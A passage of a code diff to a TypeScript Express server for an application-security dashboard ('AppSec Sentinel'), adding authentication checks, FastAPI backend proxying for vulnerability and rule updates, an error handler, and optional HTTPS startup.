+  app.patch('/api/vulns/:id', requireAuth, asyncHandler(async (req: Request, res: Response) => {
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi(`/api/v1/vulns/${encodeURIComponent(req.params.id)}`, {
+          method: 'PATCH',
+        });
+        const data = (await resp.json().catch(() => ({}))) as { detail?: string; error?: string; [k: string]: unknown };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ...data,
+          ok: resp.ok,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
+    }
     const vuln = state.vulns.find((v) => v.id === req.params.id);
     if (!vuln) {
       res.status(404).json({ error: 'Không tìm thấy lỗ hổng.' });
@@ -1223,20 +2354,46 @@ async function startServer() {
     saveState(state);
     broadcast('snapshot', computeSnapshot());
     res.json({ ok: true, vuln, snapshot: computeSnapshot() });
-  });
+  }));
 
-  app.patch('/api/rules/:id', (req: Request, res: Response) => {
-    const rule = state.rules.find((r) => r.id === req.params.id);
-    if (!rule) {
-      res.status(404).json({ error: 'Không tìm thấy quy tắc.' });
-      return;
-    }
+  app.patch('/api/rules/:id', requireAuth, asyncHandler(async (req: Request, res: Response) => {
     const { enabled, autoBlock, thresholdValue, blockTtlMinutes } = req.body as {
       enabled?: boolean;
       autoBlock?: boolean;
       thresholdValue?: number;
       blockTtlMinutes?: number;
     };
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      try {
+        const resp = await callFastApi(`/api/v1/rules/${encodeURIComponent(req.params.id)}`, {
+          method: 'PATCH',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            enabled,
+            auto_block: autoBlock,
+            threshold_value: thresholdValue,
+            block_ttl_minutes: blockTtlMinutes,
+          }),
+        });
+        const data = (await resp.json().catch(() => ({}))) as { detail?: string; error?: string };
+        const snapshot = await resolveCurrentSnapshot();
+        if (resp.ok) broadcast('snapshot', snapshot);
+        res.status(resp.status).json({
+          ok: resp.ok,
+          error: data.detail || data.error,
+          snapshot,
+        });
+        return;
+      } catch {
+        res.status(502).json({ error: 'Không kết nối được FastAPI backend.' });
+        return;
+      }
+    }
+    const rule = state.rules.find((r) => r.id === req.params.id);
+    if (!rule) {
+      res.status(404).json({ error: 'Không tìm thấy quy tắc.' });
+      return;
+    }
     if (typeof enabled === 'boolean') rule.enabled = enabled;
     if (typeof autoBlock === 'boolean') rule.autoBlock = autoBlock;
     if (typeof thresholdValue === 'number' && Number.isFinite(thresholdValue) && thresholdValue >= 1 && thresholdValue <= 10000) {
@@ -1253,9 +2410,9 @@ async function startServer() {
     saveState(state);
     broadcast('snapshot', computeSnapshot());
     res.json({ ok: true, rule, snapshot: computeSnapshot() });
-  });
+  }));
 
-  app.patch('/api/roadmap/:taskId', (req: Request, res: Response) => {
+  app.patch('/api/roadmap/:taskId', requireAuth, (req: Request, res: Response) => {
     const task = state.roadmap.find((t) => t.id === req.params.taskId);
     if (!task) {
       res.status(404).json({ error: 'Không tìm thấy hạng mục lộ trình.' });
@@ -1267,7 +2424,11 @@ async function startServer() {
     res.json({ ok: true, task, snapshot: computeSnapshot() });
   });
 
-  app.post('/api/reset', (_req: Request, res: Response) => {
+  app.post('/api/reset', requireAuth, (_req: Request, res: Response) => {
+    if (activeDataMode === 'fastapi' && FASTAPI_BACKEND_URL) {
+      res.status(400).json({ error: 'Chức năng đặt lại dữ liệu mẫu chỉ áp dụng cho Chế độ Mô phỏng.' });
+      return;
+    }
     const fresh = createInitialState();
     state.events = fresh.events;
     state.blockedIps = fresh.blockedIps;
@@ -1281,6 +2442,15 @@ async function startServer() {
     saveState(state);
     broadcast('snapshot', computeSnapshot());
     res.json({ ok: true, snapshot: computeSnapshot() });
+  });
+
+  app.use((err: unknown, _req: Request, res: Response, _next: NextFunction) => {
+    if (err instanceof PersistenceError) {
+      res.status(500).json({ error: err.message });
+      return;
+    }
+    console.error('[EXPRESS] Unhandled route error:', err);
+    res.status(500).json({ error: 'Lỗi nội bộ máy chủ.' });
   });
 
   if (process.env.NODE_ENV !== 'production') {
@@ -1298,9 +2468,17 @@ async function startServer() {
     });
   }
 
-  app.listen(PORT, '0.0.0.0', () => {
-    console.log(`AppSec Sentinel server listening on http://0.0.0.0:${PORT}`);
-  });
+  if (IS_PRODUCTION && hasDirectTlsCertificates()) {
+    const cert = fs.readFileSync(TLS_CERT_PATH);
+    const key = fs.readFileSync(TLS_KEY_PATH);
+    https.createServer({ cert, key }, app).listen(PORT, '0.0.0.0', () => {
+      console.log(`AppSec Sentinel HTTPS server listening on https://0.0.0.0:${PORT}`);
+    });
+  } else {
+    http.createServer(app).listen(PORT, '0.0.0.0', () => {
+      console.log(`AppSec Sentinel server listening on http://0.0.0.0:${PORT}`);
+    });
+  }
 }
 
 startServer();
